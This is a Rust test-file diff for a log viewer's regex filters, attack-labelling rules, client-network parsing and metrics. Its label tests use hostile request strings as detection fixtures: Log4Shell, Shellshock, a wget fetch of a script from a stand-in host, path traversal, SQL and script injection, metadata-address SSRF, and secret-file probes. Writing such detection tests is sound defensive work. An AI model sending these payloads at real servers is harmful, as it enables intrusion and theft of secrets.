@@ -420,6 +420,37 @@ fn bad_expressions_say_where() {
 }
 
 #[test]
+fn a_filter_finds_a_regular_expression_between_slashes() {
+    let mut record = Record::new(6, 0, 0);
+    record.push("MESSAGE", b"GET /a/../etc/passwd took 1234 ms");
+    record.push("SYSLOG_IDENTIFIER", b"access");
+    let hit = |text: &str| filter::parse(text).unwrap().matches(&record);
+    assert!(hit(r"message ~ /took [0-9]{4} ms$/"));
+    assert!(!hit(r"message ~ /took [0-9]{5} ms/"));
+    assert!(hit(r"message !~ /POST/ and id ~ /^acc(ess|ept)$/"));
+    assert!(hit(r"message ~ /\.\.\/etc\//"), "a slash in it");
+    assert!(!hit("message ~ /get/") && hit("message ~ /get/i"));
+    assert!(hit("(message ~ /TOOK/i)") && !hit("not (message ~ /TOOK/i)"));
+    assert!(!hit("nothing ~ /./") && hit("nothing !~ /./"));
+    // Plain text stays plain text, slashes and dots with it.
+    assert!(hit(r#"message ~ "/etc/passwd""#) && !hit(r#"message ~ "t.ok""#));
+    assert!(hit("id = access"));
+    let wrong = |text: &str| filter::parse(text).unwrap_err();
+    assert_eq!(wrong("message ~ /a(b/").at, 11 + 3);
+    assert!(wrong("message ~ /dev/null").why.contains("quote"));
+    assert!(wrong("message ~ /dev").why.contains("quote"));
+    assert!(wrong("priority ~ /err/").why.contains("level"));
+    assert_eq!(
+        filter::parse("message ~ /a/"),
+        filter::parse("message ~  /a/")
+    );
+    assert_ne!(
+        filter::parse("message ~ /a/"),
+        filter::parse("message ~ /a/i")
+    );
+}
+
+#[test]
 fn civil_dates() {
     assert_eq!(time::civil(0), (1970, 1, 1));
     assert_eq!(time::civil(19_723), (2024, 1, 1));
@@ -2795,4 +2826,316 @@ fn crash_screenshots_are_binned_by_program() {
     second.push("MESSAGE", b"driver net1 (pid 980) died");
     assert_eq!(bin_of(&first), bin_of(&second));
     assert_eq!(bin_of(&first), "devmgr: driver net (pid ) died");
+}
+
+#[test]
+fn a_label_names_a_record_by_the_first_rule_that_fits() {
+    use crate::label;
+    let text = "# mine\nlabel \"slow\" where message ~ /took \\d{4,} ms/\n";
+    assert!(
+        crate::limit::parse_rules(text).is_ok(),
+        "the limiter leaves it"
+    );
+    let labels = label::together(
+        label::parse(text).unwrap(),
+        label::parse(label::BUILTIN).unwrap(),
+    );
+    let of = |fields: &[(&str, &str)]| {
+        let mut record = Record::new(6, 0, 0);
+        for (name, value) in fields {
+            record.push(name, value.as_bytes());
+        }
+        label::of(&labels, &record).map(String::from)
+    };
+    assert_eq!(
+        of(&[("MESSAGE", "it took 1234 ms")]).as_deref(),
+        Some("slow")
+    );
+    // What is no request is no attack, whatever its words.
+    assert_eq!(
+        of(&[("MESSAGE", "login: root logged in, /etc/passwd read")]),
+        None
+    );
+    // Its own label is not said again.
+    assert_eq!(
+        of(&[("MESSAGE", "took 9999 ms"), ("LABEL", "theirs")]),
+        None
+    );
+    let web = |message: &str| of(&[("FG_STATUS", "404"), ("MESSAGE", message)]);
+    for (message, name) in [
+        ("200 GET /?x=${jndi:ldap://e}", "code injection"),
+        ("404 GET /a?c=1;wget+http://x/a.sh", "shell command"),
+        ("400 GET /../../etc/passwd HTTP/1.1", "path traversal"),
+        ("404 GET /x?id=1%27%20or%201=1", "SQL injection"),
+        ("200 GET /?q=%3Cscript%3E", "script injection"),
+        (
+            "404 GET /go?url=http://169.254.169.254/",
+            "request to another server",
+        ),
+        (
+            "404 POST /cgi-bin/luci/;stok=/locale",
+            "router or camera exploit",
+        ),
+        (
+            "404 POST /vendor/phpunit/src/Util/PHP/eval-stdin.php",
+            "server software exploit",
+        ),
+        ("404 GET /.env", "looks for secrets"),
+        ("404 GET /redmine/config/secrets.yml", "looks for secrets"),
+        ("404 GET /token.json", "looks for secrets"),
+        ("308 GET /blog/wp-includes/wlwmanifest.xml", "WordPress"),
+        ("404 GET /actuator/env", "looks for admin pages"),
+    ] {
+        assert_eq!(web(message).as_deref(), Some(name), "{message}");
+    }
+    assert_eq!(web("200 GET /style.css?v=3  13079 bytes"), None);
+    assert_eq!(web("200 GET /  13079 bytes  192.0.2.0/24 tcp"), None);
+    for (message, name) in [
+        (
+            "login refused peer=192.0.2.1:9 user=\"root\"",
+            Some("refused login"),
+        ),
+        (
+            "Failed password for root from 192.0.2.1 port 9 ssh2",
+            Some("refused login"),
+        ),
+        (
+            "connection ended peer=192.0.2.1:9 user=\"a\" login=false refusals=0 sessions=0",
+            Some("never logged in"),
+        ),
+        (
+            "connection ended peer=192.0.2.1:9 user=\"a\" login=true refusals=0",
+            None,
+        ),
+        ("login accepted peer=192.0.2.1:9 user=\"root\"", None),
+        (
+            "security: tls handshake failed peer=\"192.0.2.1:9\"",
+            Some("broken handshake"),
+        ),
+    ] {
+        assert_eq!(of(&[("MESSAGE", message)]).as_deref(), name, "{message}");
+    }
+    // Any server's access log, and what a browser says of itself is none.
+    assert_eq!(
+        of(&[(
+            "MESSAGE",
+            r#"192.0.2.1 - - "GET /.git/config HTTP/1.1" 404 162"#
+        )])
+        .as_deref(),
+        Some("looks for secrets")
+    );
+    let browser = "user-agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like \
+                   Gecko) Chrome/150.0 Safari/537.36\naccept: text/html,*/*;q=0.8\n\
+                   accept-language: en;q=0.8,id;q=0.7\nreferer: https://demo.example/";
+    let fields = |agent: &str| {
+        of(&[
+            ("FG_STATUS", "200"),
+            ("MESSAGE", "200 GET /"),
+            ("FG_FIELDS", agent),
+        ])
+    };
+    assert_eq!(fields(browser), None);
+    assert_eq!(
+        fields("user-agent: () { :; }; /bin/id").as_deref(),
+        Some("code injection")
+    );
+    assert_eq!(
+        of(&[
+            ("FG_STATUS", "400"),
+            ("FG_REFUSED", "BareLf"),
+            ("MESSAGE", "400")
+        ])
+        .as_deref(),
+        Some("malformed request")
+    );
+}
+
+#[test]
+fn the_built_in_rules_read_and_ones_own_come_first() {
+    use crate::{label, metric};
+    let builtin = label::parse(label::BUILTIN).unwrap();
+    let names: Vec<&str> = builtin.iter().filter_map(|l| l.name.as_deref()).collect();
+    assert_eq!(names.len(), 15, "{names:?}");
+    // Each line is a label, a metric or a comment: a misspelt one is no rule.
+    for line in label::BUILTIN.lines().map(str::trim) {
+        assert!(
+            line.is_empty()
+                || line.starts_with('#')
+                || label::is_label(line)
+                || metric::is_metric(line),
+            "{line}"
+        );
+    }
+    assert!(
+        crate::limit::parse_rules(label::BUILTIN)
+            .unwrap()
+            .is_empty()
+    );
+    let own = "label \"WordPress\" where id = blog\nnolabel where client = \"192.0.2.0/24\"\n";
+    let all = label::together(label::parse(own).unwrap(), builtin);
+    assert_eq!(all.len(), 16, "one replaced, one more");
+    let mut record = Record::new(6, 0, 0);
+    record.push("MESSAGE", b"404 GET /wp-login.php HTTP/1.1");
+    assert_eq!(label::of(&all, &record), Some("looks for admin pages"));
+    record.push("CLIENT", b"192.0.2.0/24");
+    assert_eq!(label::of(&all, &record), None);
+    let error = |text: &str| label::parse(text).unwrap_err();
+    assert_eq!(error("\nlabel nothing").line, 2);
+    assert!(error("label \"a\" where message ~ /(/").why.contains('('));
+    assert!(error("label \"\" where id = a").why.contains("NAME"));
+    assert!(error("nolabel id = a").why.contains("where"));
+    assert!(!label::is_label("labels") && !metric::is_metric("metrics"));
+}
+
+#[test]
+fn a_clients_network_is_read_as_programs_write_it() {
+    use crate::client::{network, of};
+    for text in [
+        "192.0.2.7",
+        "192.0.2.7:4022",
+        "192.0.2.0/24",
+        "\"192.0.2.9:1\"",
+        "::ffff:192.0.2.7",
+    ] {
+        assert_eq!(network(text).as_deref(), Some("192.0.2.0/24"), "{text}");
+    }
+    for text in ["2001:db8:5:9::1", "[2001:db8:5::1]:22", "2001:db8:5::/48"] {
+        assert_eq!(network(text).as_deref(), Some("2001:db8:5::/48"), "{text}");
+    }
+    for text in ["", "12:30", "1.2.3", "host.example", "300.1.1.1"] {
+        assert_eq!(network(text), None, "{text}");
+    }
+    let said = |message: &str, field: Option<(&str, &str)>| {
+        let mut record = Record::new(6, 0, 0);
+        record.push("MESSAGE", message.as_bytes());
+        if let Some((name, value)) = field {
+            record.push(name, value.as_bytes());
+        }
+        of(&record)
+    };
+    let net = Some(String::from("192.0.2.0/24"));
+    for message in [
+        "Failed password for root from 192.0.2.1 port 5 ssh2",
+        "tls handshake failed peer=\"192.0.2.1:80\" error=1",
+        "192.0.2.1 - - [30/Dec] \"GET / HTTP/1.1\" 200",
+    ] {
+        assert_eq!(said(message, None), net, "{message}");
+    }
+    assert_eq!(said("404 GET /", Some(("FG_FROM", "192.0.2.0/24"))), net);
+    assert_eq!(said("eth0: 192.0.2.1 renewed", None), None);
+    assert_eq!(said("from 192.0.2.1 x", Some(("CLIENT", "theirs"))), None);
+}
+
+#[test]
+fn a_metric_is_a_number_for_each_value_of_a_field() {
+    use crate::metric::{self, Group};
+    let one = |text: &str| metric::parse_one(text).unwrap();
+    let record = |level: u8, fields: &[(&str, &str)]| {
+        let mut record = Record::new(level, 0, 0);
+        for (name, value) in fields {
+            record.push(name, value.as_bytes());
+        }
+        record
+    };
+    let log = [
+        record(4, &[("CLIENT", "a"), ("LABEL", "x"), ("BYTES", "10")]),
+        record(6, &[("CLIENT", "a"), ("LABEL", "y"), ("BYTES", "300")]),
+        record(6, &[("CLIENT", "a"), ("BYTES", "5")]),
+        record(6, &[("CLIENT", "b"), ("LABEL", "x"), ("BYTES", "none")]),
+        record(6, &[("CLIENT", "b"), ("MESSAGE", "let in")]),
+        record(3, &[("LABEL", "x")]),
+        record(6, &[("CLIENT", "c")]),
+    ];
+    let of = |text: &str| one(text).groups(log.iter());
+    let short = |groups: &[Group]| -> Vec<(String, u64)> {
+        groups.iter().map(|g| (g.key.clone(), g.value)).collect()
+    };
+    // Marked first, whatever its number; what counts nothing is not there.
+    let groups =
+        of("\"A\" count where label = \"*\" by client split label mark message ~ /^let in$/");
+    assert_eq!(
+        short(&groups),
+        [(String::from("b"), 1), (String::from("a"), 2)]
+    );
+    assert_eq!(
+        (groups[0].marked, groups[0].records.as_slice()),
+        (1, &[3, 4][..])
+    );
+    assert_eq!(
+        (groups[1].counted, groups[1].records.as_slice()),
+        (2, &[0, 1, 2][..])
+    );
+    assert_eq!(groups[1].parts.len(), 2);
+    // Any field, any measure; a value that is no number is not counted.
+    assert_eq!(
+        short(&of("\"B\" sum BYTES by client")),
+        [(String::from("a"), 315)]
+    );
+    assert_eq!(
+        short(&of("\"B\" max BYTES by client")),
+        [(String::from("a"), 300)]
+    );
+    assert_eq!(short(&of("\"C\"")), [(String::new(), 7)]);
+    let levels = short(&of("\"D\" where client = \"*\" by level"));
+    assert_eq!(
+        levels,
+        [(String::from("info"), 5), (String::from("warning"), 1)]
+    );
+    // The clauses' words in quotes and expressions are none.
+    let tricky =
+        one(r#""by where" where message ~ /a by b split " \/ mark/ and id = "x by y" by id"#);
+    assert_eq!(tricky.name, "by where");
+    assert_eq!(tricky.by, Some(filter::selector("id")));
+    assert_eq!(
+        tricky.query(r#"a*"b\c"#),
+        r#"SYSLOG_IDENTIFIER = "a\*\"b\\\\c""#
+    );
+    let found = filter::parse(&tricky.query(r#"a*"b\c"#)).unwrap();
+    assert!(found.matches(&record(6, &[("SYSLOG_IDENTIFIER", r#"a*"b\c"#)])));
+    assert!(!found.matches(&record(6, &[("SYSLOG_IDENTIFIER", r#"axx"b\c"#)])));
+    // Its own query finds a group's records.
+    let metric = one("\"A\" where label = \"*\" by client");
+    let filter = filter::parse(&metric.query("a")).unwrap();
+    assert_eq!(log.iter().filter(|r| filter.matches(r)).count(), 3);
+    for (text, why) in [
+        ("count by id", "name"),
+        ("\"a\" id = b", "after its name"),
+        ("\"a\" by id where id = b", "order"),
+        ("\"a\" count sum BYTES", "order"),
+        ("\"a\" by two words", "one field"),
+        ("\"a\" sum", "one field"),
+        ("\"a\" where id =", "value"),
+    ] {
+        let error = metric::parse_one(text).unwrap_err();
+        assert!(error.contains(why), "{text}: {error}");
+    }
+    let builtin = metric::parse(crate::label::BUILTIN).unwrap();
+    assert_eq!(builtin.len(), 5);
+    let own = metric::parse("metric \"Attackers\" count by id").unwrap();
+    let all = metric::together(own, builtin);
+    assert_eq!(all.len(), 5);
+    assert_eq!(all.last().unwrap().by, Some(filter::selector("id")));
+}
+
+#[test]
+fn a_regular_expression_finds_what_begins_anywhere() {
+    use crate::regex::Regex;
+    let hit = |pattern: &str, text: &str| {
+        Regex::new(pattern, false)
+            .unwrap()
+            .is_match(text.as_bytes())
+    };
+    // What may match nothing matches everywhere, the empty text and the end too.
+    for pattern in ["", "x*", "(a|)", "$", "^", r"\b", "a?$"] {
+        assert!(hit(pattern, "some text"), "{pattern}");
+    }
+    assert!(hit("", "") && hit("^$", "") && !hit(r"\b", "") && !hit("a", ""));
+    // A first character that is a class, a fold, an assertion, no ASCII.
+    assert!(hit("[^a-z]b", "aab b") && !hit("[^a-z]b", "aabb"));
+    assert!(hit(r"\bcat", "a cat") && !hit(r"\bcat", "concat"));
+    assert!(hit("(?i)CAT", "a cAt") && hit("\u{e9}t", "un \u{e9}t\u{e9}") && hit(".$", "\u{e9}"));
+    assert!(hit("(foo|ba+r)$", "xx baaar") && !hit("(foo|ba+r)$", "xx baaar "));
+    // A thread begun goes on where none can begin.
+    assert!(hit("a[0-9]+z", "--a123z--") && !hit("a[0-9]+z", "--a12-z--"));
+    assert!(hit("^ab", "ab") && !hit("^ab", "xab"));
 }
